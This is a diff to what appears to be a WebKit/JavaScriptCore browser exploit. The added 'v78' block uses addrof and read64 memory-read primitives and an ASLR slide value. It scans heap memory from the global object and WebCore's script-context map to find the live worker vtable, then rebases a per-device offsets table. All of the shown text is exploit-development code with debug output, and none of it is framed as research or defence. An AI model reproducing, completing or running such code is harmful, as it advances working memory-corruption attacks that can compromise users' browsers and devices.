@@ -9486,6 +9486,53 @@ let _namedCand = null;
           try { print('v77: magicNom=0x' + _r32(offsets.jsc_base).toString(16)); } catch (e) { print('v77: magicNom ERR'); }
           try { print('v77: vtSld=0x' + _bare(read64(offsets.WebCore__DedicatedWorkerGlobalScope_vtable + _slideA)).toString(16)); } catch (e) { print('v77: vtSld ERR'); }
           try { print('v77: vtNom=0x' + _bare(read64(offsets.WebCore__DedicatedWorkerGlobalScope_vtable)).toString(16)); } catch (e) { print('v77: vtNom ERR'); }
+          /* v78: the row's vtable VA belongs to another build - find the live one off the real worker */
+          const _v78Key = 'WebCore__DedicatedWorkerGlobalScope_vtable';
+          const _v78Row = offsets[_v78Key];
+          const _v78Code = (q) => q !== null && q >= _CACHE_LO && q < _CACHE_HI && (q & 3n) === 0n;
+          const _v78Heap = (q) => q !== null && q >= 0x100000000n && q < 0x10000000000n && (q & 7n) === 0n;
+          const _v78Rd = (a) => { try { return _bare(read64(a)); } catch (e) { return null; } };
+          const _v78Shape = (v) => {
+            for (let i = 0n; i < 8n; i++) { if (!_v78Code(_v78Rd(v + i * 8n))) return false; }
+            return true;
+          };
+          let _v78Vt = null, _v78Ctx = null, _v78How = '', _v78N = 0, _gW = null;
+          try { _gW = addrof(globalThis); } catch (e) { _gW = null; }
+          print('v78: g=0x' + (_gW === null ? 'x' : _gW.toString(16)) + ' rowVt=0x' + _v78Row.toString(16));
+          if (_v78Heap(_gW)) {
+            for (let o = 0x100n; o <= 0x500n && _v78Vt === null; o += 8n) {
+              const q = _v78Rd(_gW + o);
+              if (!_v78Heap(q)) continue;
+              const v = _v78Rd(q);
+              if (!_v78Code(v)) continue;
+              _v78N++;
+              if (!_v78Heap(_v78Rd(q + 0x150n)) || !_v78Heap(_v78Rd(q + 0x160n))) continue;
+              const id = _v78Rd(q + 0x138n);
+              if (id === null || id >= 0x100000000n) continue;
+              if (!_v78Shape(v)) continue;
+              _v78Vt = v; _v78Ctx = q; _v78How = 'g+' + o.toString(16);
+            }
+          }
+          if (_v78Vt === null) {
+            const cs = _v78Rd(offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts + _slideA);
+            if (_v78Heap(cs)) {
+              const ln = _r32(cs - 4n);
+              const n = (ln > 0 && ln <= 64) ? ln : 8;
+              for (let i = 0; i < n && _v78Vt === null; i++) {
+                const e = _v78Rd(cs + 0x30n * BigInt(i) + 0x20n);
+                if (!_v78Heap(e)) continue;
+                const v = _v78Rd(e);
+                if (_v78Code(v) && _v78Shape(v)) { _v78Vt = v; _v78Ctx = e; _v78How = 'ctx' + i; }
+              }
+            }
+          }
+          print('v78: liveVt=0x' + (_v78Vt === null ? 'x' : _v78Vt.toString(16)) + ' cands=' + _v78N + ' via=' + (_v78How || 'none'));
+          if (_v78Vt !== null) {
+            offsets[_v78Key] = _v78Vt - _slideA;
+            print('v78: rebased=0x' + offsets[_v78Key].toString(16) + ' lands=0x' + (offsets[_v78Key] + _slideA).toString(16) + ' rowOff=0x' + (_v78Vt - (_v78Row + _slideA)).toString(16));
+            _proven = { k: device_model, s: _slideA };
+            _gateSeen = true;
+          }
           let _gA = -1, _g0 = -1;
           try { _gA = _gateAt(_slideA, offsets); } catch (e) { print('v76: gateA THREW ' + (e && e.message)); }
           print('v76: gateA=' + _gA);
